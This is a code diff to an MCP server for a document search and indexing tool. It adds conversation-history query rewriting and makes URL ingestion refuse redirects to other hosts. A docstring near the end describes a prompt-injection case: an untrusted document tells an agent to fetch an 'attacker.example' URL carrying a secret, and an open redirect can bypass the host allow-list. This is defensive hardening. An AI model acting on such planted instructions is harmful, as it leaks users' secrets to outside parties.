@@ -450,6 +450,7 @@ def _add_read_tools(server: MCPServer, call: ToolCall) -> None:
         workspace: str | None = None,
         like_chunk_id: str | None = None,
         answer_order: bool = False,
+        history: list[dict[str, str]] | None = None,
     ) -> str:
         """Find the passages that best match a query (hybrid search + rerank, no LLM),
         or with like_chunk_id (a passage's chunk_id, from a citation or an earlier
@@ -460,7 +461,12 @@ def _add_read_tools(server: MCPServer, call: ToolCall) -> None:
         exclude_chunk_ids narrow where to look; uploaded_after/uploaded_before (ISO
         dates, "2024-05-31") keep documents uploaded in that range. answer_order lists
         them as an answer reads them: an archived document (by name or tag) after the
-        current one, unless the query asks about the past."""
+        current one, unless the query asks about the past. history (a follow-up's
+        conversation, oldest first, [{"role": "user"|"assistant", "content": ...}])
+        has the server rewrite the query with it first, as an answer's search is (one
+        LLM call); the rewrite is shown."""
+
+        turns = trim_history(list(history or []))
 
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             if not query.strip() and not like_chunk_id:
@@ -478,10 +484,14 @@ def _add_read_tools(server: MCPServer, call: ToolCall) -> None:
                 options["like_chunk_id"] = like_chunk_id
             if answer_order:
                 options["order"] = "answer"
-            response = client.search_response(query, filenames, top_k, tags, options)
-            return format_passages(
+            response = client.search_response(
+                query, filenames, top_k, tags, options, history=turns or None
+            )
+            found = format_passages(
                 response.get("results", []), weak=bool(response.get("weak_matches"))
             )
+            searched_as = response.get("searched_as")
+            return f"(searched as: {searched_as})\n{found}" if searched_as else found
 
         return await call(work, workspace)
 
@@ -997,7 +1007,7 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
         server; the full key). filename names it; tags tag it. A document already
         indexed under that name from somewhere else is kept unless replace is true."""
 
-        _allowed_url(url)
+        limited = _allowed_url(url)
 
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             if not replace and filename and filename.strip():
@@ -1007,7 +1017,15 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
                         f"'{taken}' is already indexed from another source; nothing was "
                         "changed. Pass replace=true to replace it, or another filename."
                     )
-            return accepted(client.upload_url(url, filename, tags=tags or (), replace=replace))
+            return accepted(
+                client.upload_url(
+                    url,
+                    filename,
+                    tags=tags or (),
+                    replace=replace,
+                    same_host_redirects=limited,
+                )
+            )
 
         result: str = await call(work, workspace)
         return result
@@ -1025,7 +1043,7 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
         (URL_INGEST_ENABLED; the full key), fetched one after another in the background,
         same host only. dry_run lists the pages and whether each is new, adding none."""
 
-        _allowed_url(url)
+        limited = _allowed_url(url)
 
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             found = client.add_sitemap(
@@ -1034,6 +1052,7 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
                 max_pages=max_pages,
                 folder=folder,
                 dry_run=dry_run,
+                same_host_redirects=limited,
             )
             urls = list(found.get("urls") or [])
             if dry_run:
@@ -1248,11 +1267,15 @@ def _refuse_unsupported(chosen: Path, client: DocragClient) -> None:
         )
 
 
-def _allowed_url(url: str) -> None:
+def _allowed_url(url: str) -> bool:
     """A ToolError unless ``url``'s host is in DOCRAG_MCP_URL_HOSTS (comma-separated;
     a name also covers its subdomains). Unset, every host is allowed: a document that
     tells the agent to add ``https://attacker.example/?d=<secret>`` sends the secret
-    out when the server fetches it, so set it when agents read untrusted documents."""
+    out when the server fetches it, so set it when agents read untrusted documents.
+
+    True when the hosts are limited: the fetch is then asked to follow no redirect to
+    another host (``same_host_redirects``), or an open redirect on an allowed host
+    would carry the URL anywhere."""
 
     allowed = [
         host.strip().lower().rstrip(".")
@@ -1260,10 +1283,11 @@ def _allowed_url(url: str) -> None:
         if host.strip()
     ]
     if not allowed:
-        return
-    host = (urlsplit(url.strip()).hostname or "").rstrip(".")
+        return False
+    host = (urlsplit(url.strip()).hostname or "").lower().rstrip(".")
     if not any(host == name or host.endswith("." + name) for name in allowed):
         raise ToolError(f"{host or url!r} is not in DOCRAG_MCP_URL_HOSTS; nothing was fetched.")
+    return True
 
 
 def _readable_file(path: str) -> Path:
